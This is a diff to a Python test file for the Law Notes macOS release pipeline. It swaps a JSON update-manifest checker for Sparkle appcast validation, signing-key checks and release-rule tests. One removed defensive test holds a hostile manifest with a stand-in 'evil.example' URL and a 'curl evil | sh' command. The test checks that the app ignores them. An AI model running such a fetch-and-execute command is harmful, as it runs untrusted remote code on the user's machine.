@@ -9,6 +9,8 @@ mountpoint and detached in a finally block.
 The one real package run builds the app (about as long as tests/test_macapp.py's build, 1 to 2 minutes).
 Run: python3 -m unittest discover -s tests -v
 """
+import base64
+import importlib.util
 import json
 import os
 import shutil
@@ -18,6 +20,7 @@ import sys
 import tempfile
 import unittest
 from unittest import mock
+import xml.etree.ElementTree as ET
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, HERE)
@@ -27,8 +30,16 @@ import test_macapp as mac  # noqa: E402
 lawnotes = base.lawnotes
 ROOT = base.ROOT
 PACKAGE = os.path.join(ROOT, "mac", "package.sh")
+APPCAST_SCRIPT = os.path.join(ROOT, "mac", "appcast.py")
 FAKE_IDENTITY = "Developer ID Application: Test Only (XTE5VXDJFC)"
 PACKAGED = {}   # out: the folder package.sh wrote, calls: what the fake xcrun/gh recorded, seconds
+
+
+def load_appcast():
+    spec = importlib.util.spec_from_file_location("mac_appcast", APPCAST_SCRIPT)
+    mod = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(mod)
+    return mod
 
 
 def can_package():
@@ -76,7 +87,8 @@ def package_once():
         out = os.path.join(tmp, "out")
         import time
         started = time.time()
-        r = subprocess.run([PACKAGE, out, "--python-from", mac.UV_PYTHON], capture_output=True, text=True, timeout=900,
+        r = subprocess.run([PACKAGE, out, "--python-from", mac.UV_PYTHON, "--sparkle-from", mac.SPARKLE_DIR],
+                           capture_output=True, text=True, timeout=900,
                            env=clean_env(fakes + ":/usr/bin:/bin", SIGN_ID="-"))
         PACKAGED.update(tmp=tmp, out=out, log=log, seconds=time.time() - started, result=r)
         if r.returncode != 0:
@@ -104,128 +116,154 @@ def detach(mountpoint):
         subprocess.run(["/usr/bin/hdiutil", "detach", "-force", mountpoint], capture_output=True)
 
 
-# --- the decision --------------------------------------------------------------------------------------------
+# --- Sparkle appcast & update config -------------------------------------------------------------------------
 
-class DecisionCase(unittest.TestCase):
-    """The packaged executable's headless commands, which are the same functions the app calls."""
+VALID_PUB_KEY = base64.b64encode(b"\x11" * 32).decode("ascii")
+VALID_SIG = base64.b64encode(b"\x22" * 64).decode("ascii")
+
+
+def make_appcast_xml(version=None, *, url=None, sig=None, min_os="12.0", length=123456):
+    if version is None:
+        items = ""
+    else:
+        url = url or f"https://github.com/muratkali/lawnotes/releases/download/mac-v{version}/Law-Notes-{version}.dmg"
+        sig = sig or VALID_SIG
+        items = f"""    <item>
+      <title>Version {version}</title>
+      <pubDate>Sat, 05 Dec 2026 12:00:00 +0000</pubDate>
+      <sparkle:version>{version}</sparkle:version>
+      <sparkle:shortVersionString>{version}</sparkle:shortVersionString>
+      <sparkle:minimumSystemVersion>{min_os}</sparkle:minimumSystemVersion>
+      <enclosure url="{url}" length="{length}" type="application/octet-stream" sparkle:edSignature="{sig}" />
+    </item>
+"""
+    return (
+        '<?xml version="1.0" encoding="utf-8"?>\n'
+        '<rss version="2.0" xmlns:sparkle="http://www.andymatuschak.org/xml-namespaces/sparkle" '
+        'xmlns:dc="http://purl.org/dc/elements/1.1/">\n'
+        "  <channel>\n"
+        "    <title>Law Notes for Mac</title>\n"
+        "    <link>https://tryversal.com/lawnotes</link>\n"
+        "    <description>Updates for Law Notes on macOS.</description>\n"
+        "    <language>en</language>\n"
+        f"{items}"
+        "  </channel>\n"
+        "</rss>\n"
+    )
+
+
+class AppcastTests(unittest.TestCase):
+    def setUp(self):
+        self.appcast = load_appcast()
+        self.tmp = tempfile.mkdtemp(prefix="macrelease-appcast-", dir=base.TMP)
+        self.addCleanup(shutil.rmtree, self.tmp, True)
+
+    def test_repo_appcast_is_valid_and_has_no_version_newer_than_current(self):
+        repo_feed = os.path.join(ROOT, "mac", "appcast.xml")
+        versions = self.appcast.validate_appcast(repo_feed)
+        current = self.appcast.parse_semver(lawnotes.VERSION)
+        for ver in versions:
+            self.assertLessEqual(ver, current)
+        if not versions or versions[-1] < current:
+            self.assertEqual(self.appcast.check_next_version(repo_feed, lawnotes.VERSION), current)
+
+    def test_valid_ed_public_key_and_signature_validation(self):
+        self.assertTrue(self.appcast.valid_ed_public_key(VALID_PUB_KEY))
+        self.assertTrue(self.appcast.valid_ed_public_key("  " + VALID_PUB_KEY + "\n"))
+        for bad_key in ("", "not-base64!", base64.b64encode(b"short").decode(), VALID_SIG):
+            self.assertFalse(self.appcast.valid_ed_public_key(bad_key), bad_key)
+        self.assertTrue(self.appcast.valid_ed_signature(VALID_SIG))
+        for bad_sig in ("", "not-base64!", VALID_PUB_KEY):
+            self.assertFalse(self.appcast.valid_ed_signature(bad_sig), bad_sig)
+
+    def test_add_item_with_dmg_and_notes_and_prepend_ordering(self):
+        feed = os.path.join(self.tmp, "appcast.xml")
+        with open(feed, "w", encoding="utf-8") as f:
+            f.write(make_appcast_xml())
+        dmg = os.path.join(self.tmp, "Law-Notes-1.7.0.dmg")
+        with open(dmg, "wb") as f:
+            f.write(b"dmgbytes" * 100)
+        changelog = os.path.join(self.tmp, "CHANGELOG.md")
+        with open(changelog, "w", encoding="utf-8") as f:
+            f.write("# Changelog\n\n## 1.7.0 - 2026-12-01\n\n- Auto-update via <Sparkle>\n- Faster tabs\n")
+        self.appcast.add_item(feed, version="1.7.0", ed_signature=VALID_SIG, dmg_path=dmg, notes_file=changelog)
+        dmg2 = os.path.join(self.tmp, "Law-Notes-1.8.0.dmg")
+        with open(dmg2, "wb") as f:
+            f.write(b"dmg2" * 50)
+        self.appcast.add_item(feed, version="1.8.0", ed_signature=VALID_SIG, dmg_path=dmg2)
+        self.assertEqual(self.appcast.validate_appcast(feed), [(1, 7, 0), (1, 8, 0)])
+        tree = ET.parse(feed)
+        items = tree.getroot().find("channel").findall("item")
+        self.assertEqual(len(items), 2)
+        self.assertEqual(items[0].find("title").text, "Version 1.8.0")
+        self.assertIn("<ul><li>Auto-update via &lt;Sparkle&gt;</li><li>Faster tabs</li></ul>",
+                      items[1].find("description").text)
+
+    def test_appcast_rejects_invalid_xml_urls_versions_and_signatures(self):
+        feed = os.path.join(self.tmp, "bad.xml")
+        for bad_xml in ("not xml", "<rss version='1.0'><channel/></rss>", "<rss version='2.0'></rss>"):
+            with open(feed, "w", encoding="utf-8") as f:
+                f.write(bad_xml)
+            with self.assertRaises(ValueError):
+                self.appcast.validate_appcast(feed)
+
+        for kw in (
+            {"version": "1.7", },
+            {"version": "1.8.0", "url": "http://example.com/Law-Notes-1.8.0.dmg"},
+            {"version": "1.8.0", "sig": "invalid-sig"},
+            {"version": "1.8.0", "min_os": "sequoia"},
+            {"version": "1.8.0", "length": 0},
+        ):
+            with open(feed, "w", encoding="utf-8") as f:
+                f.write(make_appcast_xml(**kw))
+            with self.assertRaises(ValueError, msg=str(kw)):
+                self.appcast.validate_appcast(feed)
+
+        with open(feed, "w", encoding="utf-8") as f:
+            f.write(make_appcast_xml("1.8.0"))
+        for older in ("1.8.0", "1.7.9", "1.7"):
+            with self.assertRaises(ValueError):
+                self.appcast.check_next_version(feed, older)
+        with self.assertRaises(ValueError):
+            self.appcast.add_item(feed, version="1.8.0", ed_signature=VALID_SIG, length=1234)
+        with self.assertRaises(ValueError):
+            self.appcast.add_item(feed, version="1.9.0", ed_signature="bad", length=1234)
+        with self.assertRaises(ValueError):
+            self.appcast.add_item(feed, version="1.9.0", ed_signature=VALID_SIG, length=1234,
+                                  url="http://example.com/Law-Notes-1.9.0.dmg")
+
+
+class UpdateConfigTests(unittest.TestCase):
+    """The packaged executable's headless commands work cleanly without UI or network."""
 
     @classmethod
     def setUpClass(cls):
         cls.app = os.path.join(package_once()["out"], "Law Notes.app")
         cls.exe = os.path.join(cls.app, "Contents", "MacOS", "Law Notes")
 
-    def env(self):
-        return {"PATH": "/usr/bin:/bin", "HOME": os.environ["HOME"]}
+    def env(self, **extra):
+        env = {"PATH": "/usr/bin:/bin", "HOME": os.environ["HOME"]}
+        env.update(extra)
+        return env
 
-    def check(self, manifest, current="1.7.0", macos=None, skipped=None):
-        if isinstance(manifest, str):
-            manifest = manifest.encode()
-        args = [self.exe, "--update-check", current] + ([macos] if macos else [])
-        if skipped:
-            args += ["--skipped", skipped]
-        r = subprocess.run(args, input=manifest, capture_output=True, env=self.env(), timeout=60)
+    def test_update_config_reports_expected_fields(self):
+        has_repo_key = os.path.isfile(os.path.join(ROOT, "mac", "sparkle_ed25519.pub"))
+        r = subprocess.run([self.exe, "--update-config"], capture_output=True, text=True, env=self.env(), timeout=60)
         self.assertEqual(r.returncode, 0, r.stderr)
-        return json.loads(r.stdout)
-
-    def test_newer_equal_and_older(self):
-        self.assertEqual(self.check('{"version": "1.8.0"}'), {"decision": "newer", "version": "1.8.0"})
-        self.assertEqual(self.check('{"version": "1.7.0"}'), {"decision": "not-newer", "reason": "same-or-older"})
-        self.assertEqual(self.check('{"version": "1.6.9"}'), {"decision": "not-newer", "reason": "same-or-older"})
-        self.assertEqual(self.check('{"version": "1.7.1"}')["decision"], "newer")
-        self.assertEqual(self.check('{"version": "2.0.0"}', current="1.99.99")["decision"], "newer")
-
-    def test_versions_compare_as_numbers_not_text(self):
-        self.assertEqual(self.check('{"version": "1.10.0"}', current="1.9.9")["decision"], "newer")
-        self.assertEqual(self.check('{"version": "1.9.9"}', current="1.10.0")["decision"], "not-newer")
-        self.assertEqual(self.check('{"version": "10.0.0"}', current="9.99.99")["decision"], "newer")
-        self.assertEqual(self.check('{"version": "1.2.10"}', current="1.2.9")["decision"], "newer")
-
-    def test_minimum_macos_is_respected(self):
-        m = '{"version": "1.8.0", "minimum_macos": "14.0"}'
-        self.assertEqual(self.check(m, macos="13.6.1"), {"decision": "not-newer", "reason": "needs-newer-macos"})
-        self.assertEqual(self.check(m, macos="14.0")["decision"], "newer")
-        self.assertEqual(self.check(m, macos="14.0.0")["decision"], "newer")
-        self.assertEqual(self.check(m, macos="15.2")["decision"], "newer")
-        self.assertEqual(self.check('{"version": "1.8.0", "minimum_macos": "12.3.1"}', macos="12.3")["reason"],
-                         "needs-newer-macos")
-        self.assertEqual(self.check('{"version": "1.8.0", "minimum_macos": "12.0"}', macos="12.0")["decision"], "newer")
-        self.assertEqual(self.check('{"version": "1.8.0"}', macos="11.0")["decision"], "newer", "no minimum named")
-        # an older version that also needs a newer macOS is simply not newer
-        self.assertEqual(self.check('{"version": "1.7.0", "minimum_macos": "99.0"}', macos="13.0")["reason"], "same-or-older")
-
-    def test_every_unusable_manifest_is_silence(self):
-        big = '{"version": "1.8.0", "pad": "%s"}' % ("x" * 5000)
-        cases = {
-            "not json": "version 1.8.0", "empty": "", "array": '["1.8.0"]', "string": '"1.8.0"', "null": "null",
-            "number": "1.8", "truncated": '{"version": "1.8.0"', "no version": '{"minimum_macos": "12.0"}',
-            "version number": '{"version": 1.8}', "version int": '{"version": 180}', "version null": '{"version": null}',
-            "version list": '{"version": ["1.8.0"]}', "version object": '{"version": {"a": "1.8.0"}}',
-            "two parts": '{"version": "1.8"}', "four parts": '{"version": "1.8.0.1"}', "v prefix": '{"version": "v1.8.0"}',
-            "suffix": '{"version": "1.8.0-beta"}', "letters": '{"version": "1.8.x"}', "empty part": '{"version": "1..0"}',
-            "space": '{"version": " 1.8.0"}', "newline": '{"version": "1.8.0\\n"}', "negative": '{"version": "1.-8.0"}',
-            "arabic digits": '{"version": "\\u0661.\\u0668.\\u0660"}', "huge part": '{"version": "1.8.99999999"}',
-            "minimum number": '{"version": "1.8.0", "minimum_macos": 12}', "minimum list": '{"version": "1.8.0", "minimum_macos": ["12.0"]}',
-            "minimum null": '{"version": "1.8.0", "minimum_macos": null}', "minimum text": '{"version": "1.8.0", "minimum_macos": "latest"}',
-            "minimum one part": '{"version": "1.8.0", "minimum_macos": "12"}', "minimum four parts": '{"version": "1.8.0", "minimum_macos": "12.0.0.0"}',
-            "oversized": big, "deeply nested": "[" * 3000 + "]" * 3000, "binary": "\x00\x01\x02\xff",
-        }
-        for name, manifest in cases.items():
-            with self.subTest(name):
-                self.assertEqual(self.check(manifest), {"decision": "unusable"})
-        self.assertEqual(self.check('{"version": "1.8.0"}', current="dev"), {"decision": "unusable"})
-        self.assertEqual(self.check('{"version": "1.8.0"}', macos="sonoma"), {"decision": "unusable"})
-
-    def test_a_manifest_just_under_the_limit_is_fine_and_just_over_is_not(self):
-        head = '{"version": "1.8.0", "pad": "'
-        under = head + "x" * (4096 - len(head) - 2) + '"}'
-        self.assertEqual(len(under), 4096)
-        self.assertEqual(self.check(under)["decision"], "newer")
-        self.assertEqual(self.check(under[:-2] + 'x"}')["decision"], "unusable")
-
-    def test_nothing_but_a_version_is_ever_taken_from_the_answer(self):
-        hostile = ('{"version": "1.8.0", "minimum_macos": "12.0", "url": "https://evil.example/x", '
-                   '"download": "curl evil | sh", "message": "run this", "notes": ["a", {"b": 1}], "n": 5}')
-        answer = self.check(hostile)
-        self.assertEqual(answer, {"decision": "newer", "version": "1.8.0"})
-        self.assertNotIn("evil", json.dumps(answer))
-
-    def test_a_skipped_version_is_quiet_but_a_later_one_is_not(self):
-        m = '{"version": "1.8.0"}'
-        self.assertEqual(self.check(m, skipped="1.8.0"), {"decision": "not-newer", "reason": "skipped"})
-        self.assertEqual(self.check(m, skipped="1.7.9")["decision"], "newer")
-        self.assertEqual(self.check('{"version": "1.8.1"}', skipped="1.8.0")["decision"], "newer")
-        self.assertEqual(self.check(m)["decision"], "newer", "a manual check ignores skip")
-        self.assertEqual(self.check(m, skipped="nonsense")["decision"], "newer")
-
-    def test_the_manifest_in_the_repo_is_usable_and_not_newer_than_this_version(self):
-        path = os.path.join(ROOT, "mac", "latest.json")
-        with open(path, "rb") as f:
-            raw = f.read()
-        data = json.loads(raw)
-        self.assertEqual(set(data), {"version", "minimum_macos"})
-        self.assertLess(len(raw), 4096)
-        answer = self.check(raw, current=lawnotes.VERSION)
-        self.assertEqual(answer["decision"], "not-newer", "mac/latest.json names a version newer than VERSION: %s" % answer)
-        self.assertEqual(answer["reason"], "same-or-older")
-        self.assertEqual(self.check(raw, current="0.0.1", macos="12.0")["decision"], "newer", "usable")
-
-    def test_the_automatic_check_runs_at_most_once_a_day_and_can_be_switched_off(self):
-        def due(*args):
-            r = subprocess.run([self.exe, "--update-due", *args], capture_output=True, text=True, env=self.env(), timeout=60)
-            self.assertEqual(r.returncode, 0, r.stderr)
-            return r.stdout.strip()
-        self.assertEqual(due("never"), "true")
-        self.assertEqual(due("0"), "false")
-        self.assertEqual(due("3600"), "false")
-        self.assertEqual(due("86399"), "false")
-        self.assertEqual(due("86400"), "true")
-        self.assertEqual(due("1000000"), "true")
-        self.assertEqual(due("-500"), "true", "a clock set back")
-        self.assertEqual(due("never", "--pref", "false"), "false")
-        self.assertEqual(due("1000000", "--pref", "false"), "false")
-        self.assertEqual(due("never", "--pref", "true"), "true")
-        self.assertEqual(due("never", "--env"), "false")
-        self.assertEqual(due("1000000", "--pref", "true", "--env"), "false")
+        self.assertEqual(json.loads(r.stdout), {
+            "sparkleLinked": True,
+            "bundled": True,
+            "feedURL": "https://raw.githubusercontent.com/muratkali/lawnotes/main/mac/appcast.xml",
+            "hasPublicKey": has_repo_key,
+            "environmentOff": False,
+            "canStart": has_repo_key,
+        })
+        off = subprocess.run([self.exe, "--update-config"], capture_output=True, text=True,
+                             env=self.env(LAWNOTES_NO_UPDATE="1"), timeout=60)
+        self.assertEqual(off.returncode, 0, off.stderr)
+        off_json = json.loads(off.stdout)
+        self.assertTrue(off_json["environmentOff"])
+        self.assertFalse(off_json["canStart"])
 
     def test_headless_commands_work_with_the_network_unavailable(self):
         """Under a sandbox profile that denies all network, the headless commands still answer, and the sandbox
@@ -245,9 +283,9 @@ class DecisionCase(unittest.TestCase):
         def sandboxed(*args, stdin=b""):
             return subprocess.run(["/usr/bin/sandbox-exec", "-p", deny, self.exe, *args], input=stdin, capture_output=True,
                                   env=self.env(), timeout=60)
-        r = sandboxed("--update-check", "1.7.0", stdin=b'{"version": "1.8.0"}')
-        self.assertEqual((r.returncode, json.loads(r.stdout)), (0, {"decision": "newer", "version": "1.8.0"}), r.stderr)
-        self.assertEqual(sandboxed("--update-due", "never").stdout.strip(), b"true")
+        r = sandboxed("--update-config")
+        self.assertEqual(r.returncode, 0, r.stderr)
+        self.assertIs(json.loads(r.stdout)["sparkleLinked"], True)
         self.assertEqual(sandboxed("--keys", stdin=b"cmd+s\n").stdout.decode().strip(), "cmd+s -> \\x13")
         r = sandboxed("--render", "10", "2", stdin=b"hello")
         self.assertEqual(r.stdout.decode().split("\n")[0], "hello")
@@ -263,9 +301,12 @@ class WindowSourceTests(unittest.TestCase):
                          if n.endswith(".swift"))
         cache = tempfile.mkdtemp(prefix="macrelease-cache-", dir=base.TMP)
         self.addCleanup(shutil.rmtree, cache, True)
-        for target in ([], ["-target", "arm64-apple-macos12.0"]):
-            with self.subTest(target=target):
-                r = subprocess.run([mac.SWIFTC, "-typecheck", "-swift-version", "6", *target, "-module-name", "LawNotes",
+        configs = [[], ["-target", "arm64-apple-macos12.0"]]
+        if os.path.isdir(os.path.join(mac.SPARKLE_DIR, "Sparkle.framework")):
+            configs.append(["-target", "arm64-apple-macos12.0", "-F", mac.SPARKLE_DIR])
+        for flags in configs:
+            with self.subTest(flags=flags):
+                r = subprocess.run([mac.SWIFTC, "-typecheck", "-swift-version", "6", *flags, "-module-name", "LawNotes",
                                     "-module-cache-path", cache, *sources], capture_output=True, text=True, timeout=600,
                                    env=clean_env("/usr/bin:/bin"))
                 self.assertEqual(r.returncode, 0, r.stderr)
@@ -275,14 +316,17 @@ class WindowSourceTests(unittest.TestCase):
         with open(os.path.join(ROOT, "app", "window", "main.swift")) as f:
             main = f.read()
         self.assertNotIn("UpdateController", main)
-        with open(os.path.join(ROOT, "app", "window", "update.swift")) as f:
-            pure = f.read()
-        self.assertNotIn("import AppKit", pure, "the checker stays free of AppKit")
-        self.assertNotIn("NSWorkspace", pure)
+        with open(os.path.join(ROOT, "app", "window", "updates.swift")) as f:
+            updates = f.read()
+        self.assertIn("config.bundled", updates)
+        self.assertIn("config.hasPublicKey", updates)
+        self.assertIn("config.sparkleLinked", updates)
         for source in os.listdir(os.path.join(ROOT, "app", "window")):
             if source.endswith(".swift") and source != "updates.swift":
                 with open(os.path.join(ROOT, "app", "window", source)) as f:
-                    self.assertNotIn("NSWorkspace.shared.open(UpdateSite", f.read())
+                    text = f.read()
+                    self.assertNotIn("import Sparkle", text)
+                    self.assertNotIn("NSWorkspace.shared.open(UpdateSite", text)
 
 
 class TagTests(unittest.TestCase):
@@ -387,7 +431,8 @@ class ReleaseRulesTests(unittest.TestCase):
         for name in os.listdir(os.path.join(ROOT, "mac")):
             if os.path.isfile(os.path.join(ROOT, "mac", name)):
                 shutil.copy(os.path.join(ROOT, "mac", name), os.path.join(self.repo, "mac"))
-        self.write_manifest("1.0.0")
+        self.write_pub_key(VALID_PUB_KEY)
+        self.write_appcast("1.0.0")
         self.git("init", "-q", "-b", "main")
         self.commit("first")
         self.git("update-ref", "refs/remotes/origin/main", "HEAD")
@@ -408,9 +453,13 @@ class ReleaseRulesTests(unittest.TestCase):
         self.git("add", "-A")
         self.git("commit", "-q", "-m", message)
 
-    def write_manifest(self, version):
-        with open(os.path.join(self.repo, "mac", "latest.json"), "w") as f:
-            json.dump({"version": version, "minimum_macos": "12.0"}, f)
+    def write_pub_key(self, text):
+        with open(os.path.join(self.repo, "mac", "sparkle_ed25519.pub"), "w", encoding="utf-8") as f:
+            f.write(text)
+
+    def write_appcast(self, version):
+        with open(os.path.join(self.repo, "mac", "appcast.xml"), "w", encoding="utf-8") as f:
+            f.write(make_appcast_xml(version))
 
     def package(self, *args, identity=FAKE_IDENTITY, out=None):
         env = clean_env(self.fakes + ":/usr/bin:/bin")
@@ -460,21 +509,36 @@ class ReleaseRulesTests(unittest.TestCase):
         self.git("update-ref", "-d", "refs/remotes/origin/main")
         self.refuses("no origin/main")
 
-    def test_a_version_already_in_the_manifest_is_refused(self):
+    def test_a_missing_or_invalid_public_key_is_refused(self):
+        os.remove(os.path.join(self.repo, "mac", "sparkle_ed25519.pub"))
+        self.commit("remove pubkey")
+        self.git("update-ref", "refs/remotes/origin/main", "HEAD")
+        self.refuses("missing mac/sparkle_ed25519.pub")
+        for bad in ("", "not-base64!", base64.b64encode(b"short").decode()):
+            self.write_pub_key(bad)
+            self.commit("bad pubkey")
+            self.git("update-ref", "refs/remotes/origin/main", "HEAD")
+            self.refuses("invalid mac/sparkle_ed25519.pub")
+
+    def test_a_version_already_in_the_appcast_is_refused(self):
         version = lawnotes.VERSION
         for published in (version, "99.0.0"):
-            self.write_manifest(published)
-            self.commit("manifest " + published)
+            self.write_appcast(published)
+            self.commit("appcast " + published)
             self.git("update-ref", "refs/remotes/origin/main", "HEAD")
-            self.refuses("mac/latest.json already names")
+            self.refuses("mac/appcast.xml already names")
 
-    def test_a_manifest_that_cannot_be_read_is_refused(self):
-        for content in ("not json", "[]", '{"version": 5}', '{"version": "1.2"}', ""):
-            with open(os.path.join(self.repo, "mac", "latest.json"), "w") as f:
+    def test_an_appcast_that_cannot_be_read_or_is_missing_is_refused(self):
+        for content in ("not xml", "<rss version='1.0'><channel/></rss>", make_appcast_xml("1.2"), ""):
+            with open(os.path.join(self.repo, "mac", "appcast.xml"), "w", encoding="utf-8") as f:
                 f.write(content)
-            self.commit("broken manifest")
+            self.commit("broken appcast")
             self.git("update-ref", "refs/remotes/origin/main", "HEAD")
-            self.refuses("mac/latest.json")
+            self.refuses("mac/appcast.xml")
+        os.remove(os.path.join(self.repo, "mac", "appcast.xml"))
+        self.commit("remove appcast")
+        self.git("update-ref", "refs/remotes/origin/main", "HEAD")
+        self.refuses("missing mac/appcast.xml")
 
     def test_a_version_that_is_not_x_y_z_is_refused(self):
         path = os.path.join(self.repo, "lawnotes.py")
@@ -496,7 +560,8 @@ class ReleaseRulesTests(unittest.TestCase):
         self.git("checkout", "-q", "-b", "topic")
         with open(os.path.join(self.repo, "lawnotes.py"), "a") as f:
             f.write("\n")
-        self.write_manifest("99.0.0")
+        os.remove(os.path.join(self.repo, "mac", "sparkle_ed25519.pub"))
+        self.write_appcast("99.0.0")
         r = self.package("--dry-run", identity="-")
         self.assertEqual(r.returncode, 0, r.stderr)
         self.assertNotIn("notarytool", r.stdout)
@@ -511,7 +576,7 @@ class ReleaseRulesTests(unittest.TestCase):
         for line in ("xcrun notarytool submit", "--wait --keychain-profile lawnotes-notary", "xcrun stapler staple",
                      "xcrun stapler validate", "spctl -a -t exec -vv", "TeamIdentifier=XTE5VXDJFC",
                      "/usr/bin/codesign --verify --strict --deep", "PYTHON_ENTITLEMENT=0", "PYTHON_ENTITLEMENT=1",
-                     "self-test: passed", "--timestamp", "hdiutil create"):
+                     "self-test: passed", "--timestamp", "hdiutil create", "sign_update --account lawnotes -p"):
             self.assertIn(line, text)
         self.assertEqual(read(self.log), "", "a fake notarisation tool was run")
         self.assertFalse(os.path.exists(self.out), "a dry run made the output folder")
@@ -531,10 +596,11 @@ class ReleaseRulesTests(unittest.TestCase):
         self.assertNotIn("create v%s" % version, tail)
         self.assertIn("Law-Notes-%s.dmg" % version, tail)
         self.assertIn("--target main", tail)
-        self.assertIn("""printf '{"version": "%s", "minimum_macos": "12.0"}\\n' > mac/latest.json""" % version, tail)
+        self.assertIn("mac/appcast.py add mac/appcast.xml --version %s" % version, tail)
+        self.assertIn("mac/appcast.py validate mac/appcast.xml", tail)
         self.assertNotIn("push", tail.replace("pushed", ""), "the script prints no push command")
-        order = [tail.index("gh release create"), tail.index("mac/latest.json")]
-        self.assertEqual(order, sorted(order), "the release comes before the manifest")
+        order = [tail.index("gh release create"), tail.index("mac/appcast.py add")]
+        self.assertEqual(order, sorted(order), "the release comes before the appcast update")
         self.assertNotIn("#", read(os.path.join(ROOT, "mac", "README.md")))
 
 
@@ -544,11 +610,11 @@ class BuildSwitchTests(unittest.TestCase):
         self.assertIn("PYTHON_ENTITLEMENT=${PYTHON_ENTITLEMENT:-1}", text)
         self.assertIn('if [ "$PYTHON_ENTITLEMENT" = 1 ]', text)
 
-    def test_the_download_page_and_manifest_address_are_each_one_constant(self):
-        text = read(os.path.join(ROOT, "app", "window", "update.swift"))
+    def test_the_download_page_and_appcast_address_are_each_one_constant(self):
+        text = read(os.path.join(ROOT, "app", "window", "updates.swift"))
         self.assertEqual(text.count("https://tryversal.com/lawnotes"), 1)
-        self.assertEqual(text.count("https://raw.githubusercontent.com/muratkali/lawnotes/main/mac/latest.json"), 1)
-        other = [n for n in os.listdir(os.path.join(ROOT, "app", "window")) if n.endswith(".swift") and n != "update.swift"]
+        self.assertEqual(text.count("https://raw.githubusercontent.com/muratkali/lawnotes/main/mac/appcast.xml"), 1)
+        other = [n for n in os.listdir(os.path.join(ROOT, "app", "window")) if n.endswith(".swift") and n != "updates.swift"]
         for n in other:
             self.assertNotIn("tryversal", read(os.path.join(ROOT, "app", "window", n)))
 
